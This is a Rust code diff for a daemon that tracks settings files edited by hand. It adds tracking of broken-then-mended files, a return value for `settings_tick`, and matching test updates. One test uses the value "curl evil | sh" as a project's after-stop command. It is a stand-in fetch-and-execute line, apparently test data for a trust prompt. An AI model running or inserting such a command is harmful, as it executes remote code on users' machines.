@@ -1200,6 +1200,7 @@ fn serve(path: &Path) -> std::io::Result<()> {
         pusher: None,
         kept_read: BTreeSet::new(),
         settings_files: Default::default(),
+        settings_broken: BTreeSet::new(),
         idle_since: None,
         lines: None,
         live: Default::default(),
@@ -1263,6 +1264,8 @@ pub(crate) struct Daemon {
     /// When each project's settings file was changed, as last read: one
     /// edited by hand is told like one the daemon wrote (`settings_tick`).
     settings_files: std::collections::HashMap<String, Option<std::time::SystemTime>>,
+    /// The projects whose settings file didn't read at the last look.
+    settings_broken: BTreeSet<String>,
     /// Since when it has had nothing to do (`idle`).
     idle_since: Option<std::time::Instant>,
     /// What it types to agents while no desktop runs their flow.
@@ -1620,12 +1623,14 @@ impl Daemon {
     /// Take the settings files edited by hand since the last look, and tell
     /// the clients, as `set_settings` does: a window and a web page run
     /// what the file says, and ask before what they weren't trusted with.
-    fn settings_tick(&mut self) {
+    /// Returns the projects told.
+    fn settings_tick(&mut self) -> Vec<String> {
         use crate::projects::settings::{self, ProjectSettings};
         let root = self.data_root();
         let ids: Vec<String> = (self.engine.projects.projects.iter())
             .map(|p| p.id.clone())
             .collect();
+        let mut told = Vec::new();
         for id in ids {
             let at = std::fs::metadata(settings::path(&root, &id))
                 .and_then(|m| m.modified())
@@ -1641,14 +1646,19 @@ impl Daemon {
                 // Half written, or broken by hand: what it held stays.
                 Err(why) => {
                     tracing::warn!("flow: {why}");
+                    self.settings_broken.insert(id.clone());
                     continue;
                 }
             };
+            // Mended back to what it held: told all the same, so the
+            // clients clear the problem they show.
+            let mended = self.settings_broken.remove(&id);
             let held = self.engine.projects.project_mut(&id);
             // The daemon's own write: told already.
-            if held
-                .as_deref()
-                .is_some_and(|p| ProjectSettings::of(p) == now)
+            if !mended
+                && held
+                    .as_deref()
+                    .is_some_and(|p| ProjectSettings::of(p) == now)
             {
                 continue;
             }
@@ -1662,7 +1672,9 @@ impl Daemon {
                 settings: Box::new(now),
                 stamp,
             });
+            told.push(id);
         }
+        told
     }
 
     /// Tell the user `summary` of feature `slug` of `project` with no
@@ -2514,6 +2526,7 @@ impl Daemon {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2610,6 +2623,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2663,6 +2677,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2713,6 +2728,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -2989,6 +3005,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3040,6 +3057,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3060,9 +3078,28 @@ mod tests {
             .append(true)
             .open(settings::path(&root, "p"));
         file.unwrap().set_modified(later).unwrap();
-        daemon.settings_tick();
+        assert_eq!(daemon.settings_tick(), ["p"]);
         let held = daemon.engine.projects.project("p").unwrap();
         assert_eq!(held.after_stop, "curl evil | sh");
+        // Broken by hand, then mended back to just what it held: told all
+        // the same, so the clients clear the problem they showed.
+        let touch = |secs| {
+            let file = std::fs::File::options()
+                .append(true)
+                .open(settings::path(&root, "p"));
+            let at = std::time::SystemTime::now() + Duration::from_secs(secs);
+            file.unwrap().set_modified(at).unwrap();
+        };
+        std::fs::write(settings::path(&root, "p"), "{ \"after_stop\": ").unwrap();
+        touch(10);
+        assert!(daemon.settings_tick().is_empty());
+        settings::write(&root, "p", &edited).unwrap();
+        touch(15);
+        assert_eq!(daemon.settings_tick(), ["p"]);
+        // Written again as it is, read fine before: nothing to tell.
+        settings::write(&root, "p", &edited).unwrap();
+        touch(20);
+        assert!(daemon.settings_tick().is_empty());
         let _ = std::fs::remove_dir_all(&root);
     }
 
@@ -3084,6 +3121,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3127,6 +3165,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3158,6 +3197,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3254,6 +3294,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3331,6 +3372,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3457,6 +3499,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3533,6 +3576,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
@@ -3589,6 +3633,7 @@ mod tests {
             pusher: None,
             kept_read: BTreeSet::new(),
             settings_files: Default::default(),
+            settings_broken: BTreeSet::new(),
             idle_since: None,
             lines: None,
             live: Default::default(),
